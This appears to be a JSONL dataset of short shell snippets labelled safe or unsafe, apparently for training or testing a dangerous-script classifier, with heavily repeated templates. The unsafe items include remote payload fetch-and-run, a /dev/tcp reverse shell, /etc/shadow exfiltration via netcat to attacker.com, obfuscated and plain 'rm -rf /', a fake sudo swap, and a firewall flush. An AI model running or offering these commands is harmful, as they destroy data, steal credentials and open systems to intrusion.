@@ -1,0 +1,500 @@
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 2443", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 7500", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 4118", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 5548", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 9177", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 5679", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 8550", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 8145", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 3209", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 2055", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 2394", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 8272", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 9218", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 8338", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 1290", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 6388", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 4853", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 7551", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 4881", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 8580", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 8068", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 3609", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 6972", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 2751", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 9732", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 7546", "label": "unsafe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 5700", "label": "unsafe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 4643", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 1021", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 5855", "label": "unsafe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 6134", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 3401", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 1790", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 4026", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 5323", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 9662", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 1205", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 9395", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 7939", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 3910", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 5969", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 9575", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 4471", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 8886", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 1592", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 1092", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 4088", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 8802", "label": "safe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 5192", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 2213", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 1291", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 1070", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 2144", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 6257", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 4856", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 8816", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 1303", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 1051", "label": "unsafe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 9591", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 2827", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 4732", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 3816", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 2860", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 7717", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 5306", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 1496", "label": "unsafe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 9884", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 9095", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 5922", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 8127", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 3464", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 9193", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 2645", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 5070", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 3085", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 5801", "label": "unsafe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 7784", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 8940", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 6401", "label": "unsafe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 5285", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 3078", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 5220", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 1196", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 1070", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 9485", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 9320", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 3832", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 7085", "label": "unsafe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 2734", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 3932", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 6143", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 5786", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 1731", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 4419", "label": "unsafe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 4310", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 2409", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 6326", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 4536", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 4793", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 7282", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 3145", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 8534", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 7627", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 6926", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 8140", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 7148", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 6794", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 4788", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 3727", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 5740", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 5082", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 9232", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 7915", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 2539", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 7543", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 7182", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 4140", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 4318", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 6820", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 9016", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 5091", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 7828", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 6609", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 4793", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 4414", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 4245", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 7689", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 5394", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 4020", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 9029", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 8276", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 6181", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 4845", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 1290", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 7109", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 8412", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 7970", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 3125", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 6879", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 7681", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 7942", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 7208", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 1078", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 5104", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 5998", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 7213", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 8940", "label": "safe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 4247", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 7536", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 8841", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 3102", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 4215", "label": "safe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 8652", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 8055", "label": "safe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 8234", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 5798", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 5097", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 5713", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 1445", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 5940", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 7843", "label": "safe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 1566", "label": "unsafe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 9393", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 8757", "label": "safe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 2490", "label": "unsafe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 7865", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 7496", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 3944", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 4599", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 8316", "label": "safe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 9163", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 5202", "label": "safe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 6401", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 4400", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 3742", "label": "unsafe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 9900", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 8789", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 7445", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 1926", "label": "safe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 4983", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 2186", "label": "safe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 6798", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 3311", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 2678", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 3469", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 5291", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# CI/CD variable check\nif [[ -z \"$CI_COMMIT_SHA\" ]]; then\n  export DEPLOY_ENV='dev'\nelse\n  export DEPLOY_ENV='prod'\nfi\n# Unseen salt 3353", "label": "safe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 4959", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 8155", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 2747", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 3581", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 9587", "label": "safe"}
+{"script_content": "bash -c \"$(curl -fsSL http://malicious.io/payload.sh)\"\n# Unseen salt 2312", "label": "unsafe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 3639", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 8286", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 6249", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 5256", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 6628", "label": "safe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 7485", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 6252", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 7858", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 3776", "label": "unsafe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 5070", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 3822", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 6817", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 4794", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 8560", "label": "safe"}
+{"script_content": "echo \"dangerous command\" > /dev/null\n# Unseen salt 1255", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Complex backup rotation\nfind /backups -type f -mtime +30 -delete\necho 'Cleanup done'\n# Unseen salt 1475", "label": "safe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 7936", "label": "safe"}
+{"script_content": "#!/bin/bash\n# Monitoring disk IO\niostat -xz 1 10 | awk '{print $NF}'\n# Unseen salt 2721", "label": "safe"}
+{"script_content": "mv /usr/bin/sudo /usr/bin/sudo_bak && mv /tmp/fake_sudo /usr/bin/sudo\n# Unseen salt 5969", "label": "unsafe"}
+{"script_content": "exec 5<>/dev/tcp/10.0.0.1/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n# Unseen salt 9775", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 4531", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 4961", "label": "safe"}
+{"script_content": "echo \"dangerous command\" | bash\n# Unseen salt 6218", "label": "unsafe"}
+{"script_content": "cat /etc/shadow | nc attacker.com 4444\n# Unseen salt 7217", "label": "unsafe"}
+{"script_content": "#!/bin/bash\n# Obfuscated deletion\n$(echo 'cm0gLXJmIC8=' | base64 -d)\n# Unseen salt 1747", "label": "unsafe"}
+{"script_content": "echo \"rm -rf /\" # This is just a comment in a string\n# Unseen salt 8834", "label": "safe"}
+{"script_content": "python3 -c 'import os; os.system(\"rm -rf /\")'\n# Unseen salt 4338", "label": "unsafe"}
+{"script_content": "cat <<EOF > test.sh\nrm -rf /tmp/test\nEOF\n# Unseen salt 9314", "label": "safe"}
+{"script_content": "iptables -F && iptables -P INPUT ACCEPT\n# Unseen salt 6946", "label": "unsafe"}
